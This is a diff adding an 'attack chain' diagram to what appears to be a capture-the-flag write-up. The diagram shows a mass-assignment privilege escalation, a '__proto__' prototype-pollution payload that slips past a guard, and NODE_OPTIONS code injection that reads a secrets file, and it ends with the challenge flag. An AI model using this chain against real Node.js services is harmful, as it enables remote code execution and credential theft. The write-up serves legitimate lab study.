@@ -51,6 +51,24 @@ only attachment was a dependency manifest, which is a strong indication that the
 library rather than in custom logic — and of the five named dependencies, only one carries a public
 prototype-pollution history.
 
+## Attack chain at a glance
+
+```text
+ [1] /api/register                  open tenant registration
+      │  PATCH /api/users/me  →  Object.assign(user, body)  →  {"tier":"operator"}
+      ▼
+ [2] POST /api/config/import        mixinDeep(config.cfg, bundle)
+      │  guard only inspects bundle.diagnostics own keys → {"__proto__":{"env":{…}}} slips past
+      ▼
+ [3] Object.prototype polluted      parameterDump() is for...in → keys appear in the ACTIVE SET
+      │  (JSON.stringify of /api/zones stays clean — that is the tell)
+      ▼
+ [4] /api/diagnostics/run           spawn() reads config.get("diagnostics.env")
+      │  NODE_OPTIONS="--import data:text/javascript,<our module>" → child runs our code
+      └─▶ execSync cat /opt/helix/secrets/operator_provisioning.secret
+          FLAG{helix_bms_csw22_prototype_pollution_rce_9f4c2a}
+```
+
 ## Reconnaissance
 
 1. Fingerprint the service.
